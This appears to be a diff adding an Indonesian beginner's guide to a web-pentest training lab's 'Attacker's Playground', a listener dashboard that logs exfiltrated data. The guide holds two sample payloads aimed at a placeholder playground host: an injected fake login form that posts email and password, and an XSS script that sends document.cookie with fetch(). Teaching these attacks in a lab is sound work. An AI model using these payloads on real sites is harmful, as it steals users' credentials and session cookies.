@@ -1,0 +1,128 @@
+APA ITU "ATTACKER'S PLAYGROUND"?
+================================
+
+Halo! Ini penjelasan super simpel, buat kamu yang baru pertama kali
+belajar web pentest. Santai, gak perlu jago dulu, baca pelan-pelan ya.
+
+Bayangin gini: kamu lagi main jadi "penyerang" (attacker). Nah, kalau
+kamu berhasil bikin korban ngirim data ke kamu (misal: password yang
+diketik korban, atau cookie login korban), data itu harus "nyampe" ke
+suatu tempat, kan? Nah, "Attacker's Playground" ini adalah TEMPAT itu.
+
+Gampangnya: Attacker's Playground = kotak surat kosong milik "penyerang".
+Apa aja yang dikirim ke kotak surat ini, bakal langsung kelihatan di
+layar, kayak notifikasi HP yang masuk satu-satu.
+
+
+DI MANA LETAKNYA?
+=================
+
+Klik tombol "Attacker's Playground" di sidebar kiri aplikasi ini. Nanti
+kebuka tab baru, isinya halaman dashboard item warna hijau-hijau kayak
+"Matrix", judulnya "Attacker's Playground / listener logs".
+
+Halaman itu isinya daftar kosong dulu di awal ("No hits yet..."). Nanti
+begitu ada sesuatu yang "nyasar" ke sana, langsung muncul satu baris baru
+paling atas. Halaman ini nge-refresh sendiri tiap 2 detik, jadi kamu gak
+perlu klik refresh manual.
+
+Anggap aja ini kayak grup WhatsApp kosong yang kamu buat sendiri, terus
+kamu kasih link-nya ke orang lain secara diam-diam (padahal link itu
+sebenernya jebakan). Begitu ada yang "kena", chat-nya otomatis muncul di
+situ.
+
+
+BUAT APA INI DIPAKE DI LAB-LAB?
+================================
+
+Playground ini gak nempel ke satu lab doang. Dia dipakai bareng-bareng di
+banyak lab yang berbeda, karena konsepnya sama: "kirim data curian ke
+tempat yang penyerang kontrol, terus penyerang bisa lihat hasilnya".
+
+Contoh 1 - Lab HTML Injection (form phishing password)
+-------------------------------------------------------
+Di lab HTML Injection, kadang kamu diminta nyuntik (inject) kode HTML ke
+suatu halaman, misalnya lewat kolom komentar atau ulasan yang gak
+disaring dengan baik oleh web-nya. Nah, kode HTML yang kamu suntik itu
+bisa berupa FORM PALSU yang keliatan kayak "form login" beneran, padahal
+itu jebakan. Contoh sederhana:
+
+    <form action="http://ALAMAT-PLAYGROUND-KAMU/">
+      <input name="email" placeholder="Email">
+      <input name="password" type="password" placeholder="Password">
+      <button type="submit">Login</button>
+    </form>
+
+Kalau ada korban yang gak sadar, ngetik email + password terus mengklik
+tombol "Login" di form palsu itu, maka email dan password yang diketik
+korban tadi bakal langsung terkirim ke Attacker's Playground kamu, dan
+kamu bisa lihat isinya di dashboard "/logs" tadi. Serem kan? Makanya ini
+cuma buat belajar di lab ini aja, jangan dipraktekin ke web asli orang
+lain tanpa izin ya!
+
+Contoh 2 - Lab XSS (curi cookie)
+---------------------------------
+Di lab XSS, kamu belajar nyuntik kode JAVASCRIPT (bukan cuma HTML) ke
+suatu halaman. Salah satu contoh serangan XSS yang paling terkenal adalah
+"nyolong" cookie punya orang lain. Cookie itu semacam "kartu tanda
+sudah-login" yang disimpan browser. Kalau cookie itu dicuri, penyerang
+bisa pura-pura jadi korban tanpa perlu tau password-nya.
+
+Contoh kode yang biasa disuntik:
+
+    <script>
+      fetch('http://ALAMAT-PLAYGROUND-KAMU/?msg=' + document.cookie)
+    </script>
+
+Begitu kode ini kejalanin di browser korban, cookie korban langsung
+"ditembak" ke Attacker's Playground kamu, dan langsung kelihatan di
+dashboard logs. Itu sebabnya lab XSS ini penting banget dipahami: kode
+kecil doang, tapi efeknya bisa fatal kalau kejadian beneran.
+
+Lab-lab lain
+------------
+Selain dua contoh di atas, playground ini juga bakal dipakai di lab-lab
+lain yang punya "pola" mirip: pokoknya kalau ada lab yang butuh
+"membuktikan" bahwa data korban benar-benar berhasil dikirim keluar ke
+tempat yang dikuasai penyerang, Attacker's Playground inilah tempat
+buktinya muncul.
+
+
+APA YANG BAKAL KELIHATAN DI DASHBOARD LOGS?
+=============================================
+
+Setiap kali ada "tembakan" masuk (baik dari form phishing, dari script
+XSS, atau dari cara lain), satu baris baru bakal muncul, dan kalau
+diklik/dibuka, kamu bisa lihat detailnya:
+
+- Method   : cara kirimnya (GET, POST, dll)
+- Waktu    : jam berapa data itu masuk
+- IP       : alamat IP yang ngirim
+- URL      : alamat lengkap yang diakses
+- Msg      : pesan singkat/label (kalau ada)
+- Query Params : data yang nempel di alamat URL (misal ?password=123)
+- Headers  : "amplop" teknis dari request (isinya info browser, cookie
+             yang ikut kekirim, dll)
+- Body     : isi "surat" utamanya (misal data form yang di-submit)
+
+Semua data ini disimpan sementara doang (di memori, bukan database), dan
+kalau kamu klik tombol "Clear", semuanya bakal dihapus bersih. Jadi aman
+buat coba-coba berkali-kali.
+
+
+INTINYA (BUAT DIINGET AJA)
+============================
+
+1. Attacker's Playground = kotak tampung buat lihat hasil serangan kamu.
+2. Alamatnya kamu taruh sebagai TUJUAN dari payload yang kamu suntik
+   (misalnya di action="..." pada form, atau di fetch(...)/img src=...
+   pada script).
+3. Begitu korban (atau kamu sendiri, waktu latihan/testing) "kena"
+   payload-nya, datanya otomatis nongol di dashboard "/logs".
+4. Ini murni buat belajar di lingkungan lab ini. Konsep yang sama kalau
+   dipakai ke web orang lain tanpa izin = ilegal. Jadi paham konsepnya
+   di sini, tapi pakenya cuma buat hal-hal yang sah (izin resmi, CTF,
+   lab latihan, dll).
+
+Selamat belajar, semoga makin paham cara kerja serangan-serangan ini,
+biar nanti bisa bantu nutup celah keamanan beneran di dunia nyata!
